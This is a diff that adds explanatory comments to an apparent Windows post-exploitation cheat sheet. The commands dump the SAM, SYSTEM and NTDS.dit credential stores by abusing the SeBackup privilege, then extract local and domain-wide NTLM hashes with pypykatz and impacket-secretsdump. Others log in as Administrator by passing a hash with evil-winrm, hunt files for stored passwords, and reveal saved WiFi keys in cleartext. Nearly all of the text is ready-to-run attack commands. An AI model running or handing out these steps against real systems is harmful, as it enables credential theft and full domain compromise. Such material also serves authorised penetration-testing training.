@@ -1382,6 +1382,9 @@ whoami /priv
 
 # 2. Export the SAM and SYSTEM hives from the registry (from a shell on the target)
 #> With SeBackup you can read the protected hives and export them: SAM+SYSTEM contain local accounts' NTLM hashes
+#- reg save : exports a registry branch to a file
+#- hklm\sam / hklm\system : the SAM (local hashes) and SYSTEM (boot key) hives
+#- C:\Temp\sam / ...\system : destination files
 reg save hklm\sam C:\Temp\sam
 reg save hklm\system C:\Temp\system
 
@@ -1393,6 +1396,8 @@ download C:\Temp\system
 ```bash
 # 4. Extract the local NTLM hashes with pypykatz (or impacket-secretsdump)
 #> Rebuild the local NTLM hashes offline from the hives, including the local Administrator's
+#- pypykatz registry --sam sam system : extracts the hashes from the SAM+SYSTEM hives
+#- impacket-secretsdump -sam sam -system system LOCAL : Impacket equivalent (offline LOCAL mode)
 pypykatz registry --sam sam system
 impacket-secretsdump -sam sam -system system LOCAL
 
@@ -1403,6 +1408,9 @@ evil-winrm -i $IP -u Administrator -H '<ADMIN_NTLM_HASH>'
 ```powershell
 # 6. On a Domain Controller: dump NTDS.dit via diskshadow + robocopy
 #> On a DC, NTDS.dit is in use: copy it from a VSS shadow copy with robocopy /b, which leverages SeBackup to bypass the ACL
+#- diskshadow /s script.txt : runs a diskshadow script that creates a shadow copy (e.g. mounts X:)
+#- robocopy /b X:\Windows\NTDS . ntds.dit : /b = backup mode (uses SeBackup, ignores ACLs)
+#- reg save hklm\system ... : saves the SYSTEM hive with the boot key
 diskshadow /s script.txt      # creates a VSS snapshot of the C: drive
 robocopy /b X:\Windows\NTDS . ntds.dit
 reg save hklm\system C:\Temp\system
@@ -1410,6 +1418,9 @@ reg save hklm\system C:\Temp\system
 ```bash
 # 7. Extract every domain hash from NTDS.dit
 #> From NTDS.dit + SYSTEM, extract every hash of the WHOLE domain offline: total compromise from a backup privilege
+#- -ntds ntds.dit : AD database copied from the DC
+#- -system system : SYSTEM hive with the decryption key
+#- LOCAL : offline file parsing (no connection)
 impacket-secretsdump -ntds ntds.dit -system system LOCAL
 ```
 
@@ -1427,11 +1438,17 @@ reg query HKCU\Software\SimonTatham\PuTTY\Sessions   # PuTTY/WinSCP sessions
 
 # 3. Recursive search for sensitive strings in files
 #> Search for "password" in files and sensitive formats (KeePass .kdbx, web.config): credentials left lying around
+#- findstr /s : recursive search through subfolders
+#- /i : case-insensitive
+#- "password pass pwd" : strings to search (space = OR)
+#- Get-ChildItem -Include ... -Recurse : finds sensitive files (KeePass, web.config, unattend.xml)
 findstr /si "password pass pwd" C:\*.xml C:\*.ini C:\*.txt C:\*.config 2>nul
 Get-ChildItem -Path C:\ -Include *.kdbx,*.config,unattend.xml,web.config -Recurse -EA SilentlyContinue
 
 # 4. Saved WiFi passwords
 #> Saved WiFi network passwords can be recovered in cleartext: sometimes they match domain passwords
+#- netsh wlan show profile : lists the saved WiFi profiles
+#- name="<SSID>" key=clear : shows the cleartext password of the given profile
 netsh wlan show profile
 netsh wlan show profile name="<SSID>" key=clear
 ```
